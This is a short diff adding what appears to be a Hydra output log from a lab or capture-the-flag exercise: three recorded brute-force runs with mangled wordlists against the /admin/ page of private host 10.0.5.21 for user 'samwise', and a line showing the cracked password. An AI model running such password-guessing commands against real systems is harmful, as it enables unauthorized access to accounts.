@@ -1,0 +1,4 @@
+# Hydra v9.5 run at 2026-02-16 15:12:18 on 10.0.5.21 http-get (hydra -l samwise -P samwise.mangled2.txt -f -o samwise_results.txt 10.0.5.21 http-get /admin/)
+# Hydra v9.5 run at 2026-02-16 15:31:55 on 10.0.5.21 http-get (hydra -l samwise -P samwise.mangled4.txt -f -o samwise_results.txt 10.0.5.21 http-get /admin/)
+# Hydra v9.5 run at 2026-02-16 15:34:12 on 10.0.5.21 http-get (hydra -l samwise -P samwise.mangled5.txt -f -o samwise_results.txt 10.0.5.21 http-get /admin/)
+[80][http-get] host: 10.0.5.21   login: samwise   password: RosieRosie
